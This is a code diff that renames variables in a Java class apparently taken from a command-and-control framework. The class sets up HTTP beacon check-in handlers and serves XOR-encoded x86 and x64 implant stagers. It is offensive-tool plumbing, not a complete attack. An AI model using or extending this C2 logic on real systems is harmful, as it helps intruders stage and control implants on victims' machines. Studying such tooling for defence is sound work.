@@ -30,19 +30,20 @@ public class BeaconSetupHTTP extends BeaconSetupC2 {
 
     public void start() throws Exception {
         this.handler = new BeaconHTTP(this.getListener(), this.getProfile(), this.getController());
-        WebServer var1 = this.ssl ? this.web.getSecureWebServer(this.getProfile(), this.port) : this.web.getWebServer(this.port);
-        if (!var1.isRegistered("beacon.http-get") && !var1.isRegistered("beacon.http-post") && !var1.isRegistered("stager") && !var1.isRegistered("stager64")) {
+        WebServer webServer = this.ssl ? this.web.getSecureWebServer(this.getProfile(), this.port) : this.web.getWebServer(this.port);
+        if (!webServer.isRegistered("beacon.http-get") && !webServer.isRegistered("beacon.http-post") && !webServer.isRegistered("stager") && !webServer.isRegistered("stager64")) {
             MalleableHook malleableHook = new MalleableHook(this.getProfile(), "beacon", "beacon handler");
-            malleableHook.setup(var1, ".http-get", this.handler.getGetHandler());
+            malleableHook.setup(webServer, ".http-get", this.handler.getGetHandler());
             malleableHook = new MalleableHook(this.getProfile(), "beacon", "beacon post handler");
-            malleableHook.setup(var1, ".http-post", this.handler.getPostHandler());
+            malleableHook.setup(webServer, ".http-post", this.handler.getPostHandler());
             if (this.getProfile().option(".host_stage")) {
                 byte[] var8 = ArtifactUtils.XorEncode(this.listener.export("x86"), "x86");
-                MalleableStager var9 = new MalleableStager(this.getProfile(), ".http-stager", var8, "x86");
-                var9.setup(var1, "stager");
+                MalleableStager malleableStager = new MalleableStager(this.getProfile(), ".http-stager", var8, "x86");
+                malleableStager.setup(webServer, "stager");
+
                 byte[] var10 = ArtifactUtils.XorEncode(this.listener.export("x64"), "x64");
-                MalleableStager var6 = new MalleableStager(this.getProfile(), ".http-stager", var10, "x64");
-                var6.setup(var1, "stager64");
+                MalleableStager malleableStager1 = new MalleableStager(this.getProfile(), ".http-stager", var10, "x64");
+                malleableStager1.setup(webServer, "stager64");
             }
 
             this.web.broadcastSiteModel();
